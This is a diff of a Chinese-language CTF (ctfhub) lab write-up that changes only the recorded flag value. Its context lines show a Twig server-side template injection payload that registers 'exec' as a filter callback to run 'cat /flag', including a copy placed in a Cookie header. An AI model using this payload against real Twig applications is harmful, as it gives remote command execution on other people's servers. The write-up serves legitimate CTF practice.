@@ -83,7 +83,7 @@ layout: null
     {{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("cat /flag")}}
     ```
 
-    页面回显 Hello ctfhub{ad6a670ffcbf28152f0cf504}，获得flag
+    页面回显 Hello ctfhub{dcd4d2d63d2af17e1cde4257}，获得flag
 
 ### Payload
 
@@ -93,6 +93,6 @@ Cookie: PHPSESSID=<有效的session>; user={{_self.env.registerUndefinedFilterCa
 
 ### flag
 
-ctfhub{ad6a670ffcbf28152f0cf504}
+ctfhub{dcd4d2d63d2af17e1cde4257}
 
 ### 总结&反思
